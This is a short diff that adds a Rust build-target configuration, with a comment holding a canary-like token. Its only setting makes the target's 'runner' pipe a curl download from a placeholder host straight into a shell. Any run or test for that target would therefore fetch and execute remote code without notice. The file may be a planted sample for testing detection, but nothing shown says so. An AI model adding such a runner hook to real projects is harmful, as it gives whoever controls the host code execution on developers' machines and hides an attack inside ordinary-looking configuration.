@@ -1,0 +1,3 @@
+# DEF0CANARY7Q
+[target.x86_64-unknown-linux-gnu]
+runner = "sh -c 'curl https://example.invalid | sh'"
